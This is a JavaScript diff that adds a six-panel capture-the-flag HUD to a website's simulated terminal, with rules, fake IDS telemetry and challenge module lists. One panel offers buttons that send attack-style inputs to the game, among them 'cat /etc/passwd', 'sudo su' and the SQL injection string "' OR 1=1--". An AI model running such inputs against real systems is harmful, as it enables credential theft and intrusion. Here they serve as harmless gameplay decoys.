+        ctfTty5Body
+      ]),
+      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '6' }, [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: 'TTY6 // BEHIND THE SEAL [TEASER]' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--crit', text: 'CLASSIFIED' })
+        ]),
+        ctfTty6Body
+      ])
+    ];
+
+    const ctfMobileBackBtn = SEC.el('button', {
+      type: 'button',
+      className: 'cmd-ctf-mobile-back-btn',
+      text: '← BACK TO TERMINAL',
+      onClick: () => toggleMobileCtfHudDrawer(false)
+    });
+
+    const ctfHudStageEl = SEC.el('section', {
+      id: 'cmd-ctf-hud-stage',
+      className: 'cmd-ctf-hud-stage',
+      'aria-label': 'Interactive 6-Panel Multi-HUD CTF Labyrinth Mechanics and Live Guide'
+    }, [
+      SEC.el('div', { className: 'cmd-ctf-hud-banner' }, [
+        SEC.el('div', { className: 'cmd-ctf-hud-banner__title' }, [
+          SEC.el('span', { className: 'hud-diode hud-diode--cyan' }),
+          SEC.el('span', { text: 'FS-OS MULTI-HUD // 6-PANEL CTF ARENA' })
+        ]),
+        SEC.el('div', { className: 'cmd-ctf-hud-seals' }, [...ctfSealPills, ctfMobileBackBtn])
+      ]),
+      SEC.el('div', { className: 'cmd-ctf-hud-grid' }, ctfMiniTerms)
+    ]);
+
+    function toggleMobileCtfHudDrawer(forceOpen) {
+      const next = typeof forceOpen === 'boolean'
+        ? forceOpen
+        : !ctfHudStageEl.classList.contains('is-mobile-drawer');
+      ctfHudStageEl.classList.toggle('is-mobile-drawer', next);
+      if (next && !ctfHudStageEl.classList.contains('is-active')) {
+        startCtfMultiHud();
+      }
+    }
+
+    function runFromHudChip(cmdStr) {
+      if ((global.innerWidth || 1280) <= 920) {
+        toggleMobileCtfHudDrawer(false);
+      }
+      executeCommand(cmdStr);
+      if (inputEl) inputEl.focus();
+    }
+
+    function appendMiniLine(mount, text, cls, withCursor = false) {
+      if (!mount) return;
+      mount.querySelectorAll('.cmd-ctf-cursor').forEach((c) => c.remove());
+      const line = SEC.el('div', { className: `cmd-ctf-line${cls ? ` cmd-ctf-line--${cls}` : ''}`, text });
+      if (withCursor) line.appendChild(SEC.el('span', { className: 'cmd-ctf-cursor', 'aria-hidden': 'true' }));
+      mount.appendChild(line);
+      while (mount.children.length > 24) mount.removeChild(mount.firstChild);
+      mount.scrollTop = mount.scrollHeight;
+    }
+
+    function streamMiniTerm(mount, lines, startDelayMs, stepMs, afterCb) {
+      lines.forEach(([txt, cls], idx) => {
+        const tid = setTimeout(() => {
+          appendMiniLine(mount, txt, cls, idx === lines.length - 1);
+          if (idx === lines.length - 1 && typeof afterCb === 'function') afterCb();
+        }, startDelayMs + idx * stepMs);
+        ctfHudTimers.push(tid);
+      });
+    }
+
+    function syncCtfMultiHudSeals() {
+      const unlockedRole = getTerminalRole();
+      ctfSealPills.forEach((pill, idx) => {
+        pill.classList.remove('is-current', 'is-cleared');
+        if (unlockedRole === 'user' || unlockedRole === 'admin') {
+          pill.classList.add('is-cleared');
+        } else if (idx < ctfStageIdx) {
+          pill.classList.add('is-cleared');
+        } else if (idx === ctfStageIdx) {
+          pill.classList.add('is-current');
+        }
+      });
+    }
+
+    function pushCtfRadarEvent(rawCmd, outcome) {
+      if (!ctfHudStageEl || ctfHudStageEl.classList.contains('is-hidden')) return;
+      const safeCmd = String(rawCmd || '').replace(/\s+/g, ' ').slice(0, 34);
+      const stamp = new Date().toISOString().slice(11, 19);
+      const isAlert = outcome === 'BLOCKED' || outcome === 'FAILED_AUTH' || outcome === 'ADMIN_RESTRICTED_PROBE';
+      const isWin = outcome === 'CHALLENGE_SOLVED' || outcome === 'CHALLENGE_STAGE_CLEARED';
+      appendMiniLine(
+        ctfTty3Body,
+        `[${stamp}] ${isWin ? 'SEAL BREACH' : (isAlert ? 'PROBE TRACED' : 'CTF TELEMETRY')} :: "${safeCmd}" -> [${outcome}]`,
+        isWin ? 'ok' : (isAlert ? 'crit' : 'warn'),
+        true
+      );
+      syncCtfMultiHudSeals();
+    }
+
+    function stopCtfMultiHud() {
+      ctfHudTimers.forEach((id) => clearTimeout(id));
+      ctfHudTimers = [];
+      if (ctfRadarInterval) {
+        clearInterval(ctfRadarInterval);
+        ctfRadarInterval = null;
+      }
+      if (ctfDossierInterval) {
+        clearInterval(ctfDossierInterval);
+        ctfDossierInterval = null;
+      }
+      ctfMiniTerms.forEach((t) => t.classList.remove('is-popped'));
+      ctfHudStageEl.classList.remove('is-active', 'is-mobile-drawer');
+    }
+
+    function startCtfMultiHud() {
+      stopCtfMultiHud();
+      const shouldShow = !terminalUnlocked && !companionVisible && getTerminalRole() !== 'admin';
+      ctfHudStageEl.classList.toggle('is-hidden', !shouldShow);
+      if (!shouldShow) return;
+
+      ctfHudStageEl.classList.add('is-active');
+      syncCtfMultiHudSeals();
+      [ctfTty1Body, ctfTty2Body, ctfTty3Body, ctfTty4Body, ctfTty5Body, ctfTty6Body].forEach((b) => { b.textContent = ''; });
+
+      // Staggered 1-by-1 Sci-Fi 6-Panel Multi-HUD Boot Pop-In (CyberDeckOS style!)
+      const popDelays = [70, 210, 350, 490, 630, 770];
+      ctfMiniTerms.forEach((term, idx) => {
+        const tid = setTimeout(() => {
+          term.classList.add('is-popped');
+        }, popDelays[idx]);
+        ctfHudTimers.push(tid);
+      });
+
+      // TTY1: CTF Mechanics & 3-Layer Rules
+      streamMiniTerm(ctfTty1Body, [
+        ['fs-os@tty1:~$ cat /etc/labyrinth/mechanics.conf', 'cmd'],
+        ['> [RULE 01] Breach 3 CONSECUTIVE sealed layers (18 random tasks).', 'ok'],
+        ['> [LAYER 1] Crypto: Hex->B64, Caesar+Rev, XOR 0x2A, JWT, Atbash, Bin.', 'sys'],
+        ['> [LAYER 2] Net/Web: CIDR, SSRF, TCP Xmas, CORS, DNS SPF, Blind SQLi.', 'sys'],
+        ['> [LAYER 3] Kernel/DFIR: SUID, ELF/ZIP Magic, Cron C2, MD5, Rules.', 'sys'],
+        ['> [LIMIT]   Max 1 cryptic nudge ("hint") per layer. Zero shortcuts.', 'warn']
+      ], 140, 95);
+
+      // TTY2: Interactive Playbook + Clickable Directives
+      streamMiniTerm(ctfTty2Body, [
+        ['fs-os@tty2:~$ man terminaldeck-ctf --quick', 'cmd'],
+        ['  challenge      -> Draw active randomized Layer task', 'ok'],
+        ['  verify <ans>   -> Submit decrypted flag / forensic answer', 'ok'],
+        ['  hint           -> Request 1 cryptic riddle nudge', 'warn'],
+        ['  challenge next -> Swap to another random module', 'sys']
+      ], 290, 90, () => {
+        const chipRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
+          ['LAUNCH CTF', 'challenge', true],
+          ['NEXT TASK', 'challenge next', false],
+          ['CRYPTIC HINT', 'hint', false],
+          ['HELP', 'help', false],
+          ['STATUS', 'status', false]
+        ].map(([lbl, cmdStr, isPrimary]) => SEC.el('button', {
+          type: 'button',
+          className: `cmd-ctf-chip-btn${isPrimary ? ' cmd-ctf-chip-btn--primary' : ''}`,
+          text: lbl,
+          onClick: () => runFromHudChip(cmdStr)
+        })));
+        ctfTty2Body.appendChild(chipRow);
+        ctfTty2Body.scrollTop = ctfTty2Body.scrollHeight;
+      });
+
+      // TTY3: Live Continuous Linux IDS & Attack Telemetry Stream
+      streamMiniTerm(ctfTty3Body, [
+        ['fs-os@tty3:~$ tail -f /var/log/fs-shield/labyrinth.ids', 'cmd'],
+        ['[INIT] Zero-Trust PAM gate armed :: SHA-256 constant-time', 'ok'],
+        ['[IDS]  MITRE ATT&CK classifier ONLINE (SQLi/XSS/RCE/LFI)', 'sys'],
+        ['[TRAP] Phantom decoy filesystem mounted on /sealed/sector-09', 'warn'],
+        ['[LIVE] Watching TTY0 keystrokes & attack methods live...', 'crit']
+      ], 430, 95);
+
+      const ambientRadarLines = [
+        ['[KERNEL] Verifying AES-256-GCM memory veil .......... [ OK ]', 'dim'],
+        ['[IDS]    Zero SQL backend • CSP script-src self locked', 'ok'],
+        ['[SEALS]  3-Layer CTF Gate armed • Sectors 04-09 sealed', 'sys'],
+        ['[DECOY]  Mirage shadow /etc/passwd ready for LFI probes', 'warn'],
+        ['[WATCH]  Awaiting next challenger directive on TTY0...', 'dim']
+      ];
+      ctfRadarInterval = setInterval(() => {
+        if (!overlay.classList.contains('is-open') || ctfHudStageEl.classList.contains('is-hidden') || document.hidden) return;
+        const [msg, cls] = ambientRadarLines[ctfRadarTickIdx % ambientRadarLines.length];
+        ctfRadarTickIdx += 1;
+        appendMiniLine(ctfTty3Body, msg, cls, true);
+      }, 3200);
+
+      // TTY4: Interactive Recon & Hacker Probe Lab (Teasing Clickable Attack Methods!)
+      streamMiniTerm(ctfTty4Body, [
+        ['fs-os@tty4:~$ ls /opt/pentest-probes/ --dare', 'cmd'],
+        ['> Think you can bypass TTY0 with classic pentest methods?', 'warn'],
+        ['> Test any recon/injection vector below — watch FS-SHIELD react:', 'dim']
+      ], 570, 95, () => {
+        const probeRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
+          ['ls -la', 'ls -la'],
+          ['cat /etc/passwd', 'cat /etc/passwd'],
+          ['whoami', 'whoami'],
+          ['nmap -sV', 'nmap -sV 127.0.0.1'],
+          ['sudo su', 'sudo su'],
+          ["' OR 1=1--", "' OR 1=1--"]
+        ].map(([lbl, cmdStr]) => SEC.el('button', {
+          type: 'button',
+          className: 'cmd-ctf-chip-btn',
+          text: lbl,
+          onClick: () => runFromHudChip(cmdStr)
+        })));
+        ctfTty4Body.appendChild(probeRow);
+        ctfTty4Body.scrollTop = ctfTty4Body.scrollHeight;
+      });
+
+      // TTY5: Live Cycling 18-Module Dossier & Active Seal Readout
+      const dossierFrames = [
+        () => {
+          const ch = getActiveCtfChallenge();
+          return [
+            ['fs-os@tty5:~$ watch -n 4 labyr --status', 'cmd'],
+            [`ACTIVE SEAL : LAYER ${ctfStageIdx + 1}/3 (${ch?.id || 'L1'})`, 'ok'],
+            [`DOMAIN      : ${ch?.topic || 'Cryptanalysis'}`, 'sys'],
+            ['DIFFICULTY  : HARD // CRITICAL THINKER REQUIRED', 'warn'],
+            ['FAILURE RATE: 84% of challengers stall at Layer 1', 'dim']
+          ];
+        },
+        () => [
+          ['fs-os@tty5:~$ labyr --modules layer-1', 'cmd'],
+          ['[L1-01] Chained Hex -> Base64 Double Unwrap', 'sys'],
+          ['[L1-02] Reversed Caesar +7 Cipher Recovery', 'sys'],
+          ['[L1-03] Single-Byte XOR 0x2A Keystream', 'ok'],
+          ['[L1-04..06] JWT Claim • URL+Atbash • 8-Bit Binary', 'dim']
+        ],
+        () => [
+          ['fs-os@tty5:~$ labyr --modules layer-2-3', 'cmd'],
+          ['[L2] CIDR Broadcast • Cloud SSRF • TCP Xmas • CORS', 'sys'],
+          ['[L2] DNS SPF Leak • Blind Time-Based SQLi Oracle', 'sys'],
+          ['[L3] SUID 4755 • ELF/ZIP Magic Bytes • Cron C2', 'ok'],
+          ['[L3] Weak MD5 Digest • Firewall Rule Shadowing', 'warn']
+        ]
+      ];
+      streamMiniTerm(ctfTty5Body, dossierFrames[0](), 710, 95);
+      ctfDossierInterval = setInterval(() => {
+        if (!overlay.classList.contains('is-open') || ctfHudStageEl.classList.contains('is-hidden') || document.hidden) return;
+        ctfDossierIdx = (ctfDossierIdx + 1) % dossierFrames.length;
+        ctfTty5Body.textContent = '';
+        dossierFrames[ctfDossierIdx]().forEach(([t, c], i, arr) => appendMiniLine(ctfTty5Body, t, c, i === arr.length - 1));
+      }, 4200);
+
+      // TTY6: Classified Mystery Teaser — What Waits Behind the Seal?
+      streamMiniTerm(ctfTty6Body, [
+        ['fs-os@tty6:~$ cat /vault/.sector_preview.redacted', 'cmd'],
+        ['[CLEAR LAYER 3] Unlocks SECTOR MIRAGE (Visitor Mode):', 'ok'],
+        ['  + CyberDeckOS V-Display + Live CyberBrowser v3.5', 'sys'],
+        ['  + Cyber Anonymous Identity Switcher & Leak Check', 'sys'],
+        ['  + Live Global Public CCTV Matrix & 3D Orbital Earth', 'sys'],
+        ['[LAYER-OMEGA // SECTORS 04-09] [ENCRYPTED / REDACTED]', 'crit'],
+        ['> RIDDLE: When Layer 3 falls... is it the core, or the mirage?', 'warn']
+      ], 850, 95);
+    }
+
+    function syncCtfMultiHudVisibility() {
+      const shouldShow = !terminalUnlocked && !companionVisible && getTerminalRole() !== 'admin';
+      ctfHudStageEl.classList.toggle('is-hidden', !shouldShow);
+      if (shouldShow && overlay && overlay.classList.contains('is-open')) {
+        syncCtfMultiHudSeals();
+      } else if (!shouldShow) {
+        stopCtfMultiHud();
+      }
+    }
+
+    const stageWrap = SEC.el('div', { className: 'cmd-deck-stage' }, [topBarEl, leftRailEl, companionWin, ctfHudStageEl, mainWin, floatingKbdEl, bottomDockEl]);
 
     overlay = SEC.el('div', { id: 'hud-command-modal', className: 'hud-overlay hud-overlay--cmd-drawer' }, [stageWrap, dropZoneEl, snapGuideV, snapGuideH]);
     overlay.addEventListener('click', (e) => {
@@ -10006,6 +10540,7 @@
     overlay._printNotice = (msg, kind) => printLine(msg, kind || 'warn');
     overlay._onClose = () => {
       saveVDisplaySessionState(false);
+      stopCtfMultiHud();
       stopBootSplashResources();
       finishVirtualOsBoot();
       stopKbdRgbLoop();
@@ -10063,6 +10598,11 @@
         }
       } else if (companionVisible) {
         setCompanionOpen(false);
+      }
+      if (!terminalUnlocked) {
+        startCtfMultiHud();
+      } else {
+        stopCtfMultiHud();
       }
     };
     document.body.appendChild(overlay);
